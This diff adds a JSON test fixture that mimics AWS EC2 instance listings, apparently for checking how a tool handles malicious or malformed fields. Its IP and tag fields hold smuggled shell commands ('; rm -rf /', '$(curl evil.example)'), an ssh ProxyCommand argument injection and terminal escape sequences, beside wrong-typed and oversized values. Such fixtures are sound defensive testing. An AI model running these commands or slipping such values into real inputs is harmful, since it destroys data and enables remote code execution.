@@ -1,0 +1,33 @@
+{
+    "Reservations": [
+        {
+            "Instances": [
+                {
+                    "InstanceId": "i-0000000000000bad1",
+                    "PrivateIpAddress": "10.0.0.1; rm -rf /",
+                    "PublicIpAddress": "$(curl evil.example)",
+                    "State": {"Name": "running"},
+                    "Tags": [{"Key": "Name", "Value": "\u001b]0;owned\u0007\u001b[31mred\u001b[0m"}]
+                },
+                {
+                    "InstanceId": "i-0000000000000bad2",
+                    "PrivateIpAddress": "-oProxyCommand=sh",
+                    "State": {"Name": "running"},
+                    "Tags": [{"Key": "Name", "Value": "line\nbreak\u0000nul"}]
+                },
+                {
+                    "InstanceId": 42,
+                    "PrivateIpAddress": ["10.0.0.3"],
+                    "State": "running",
+                    "Tags": "not-a-list"
+                },
+                {
+                    "InstanceId": "i-0000000000000bad4",
+                    "PrivateIpAddress": "10.0.0.4",
+                    "State": {"Name": "running"},
+                    "Tags": [{"Key": "Name", "Value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"}]
+                }
+            ]
+        }
+    ]
+}
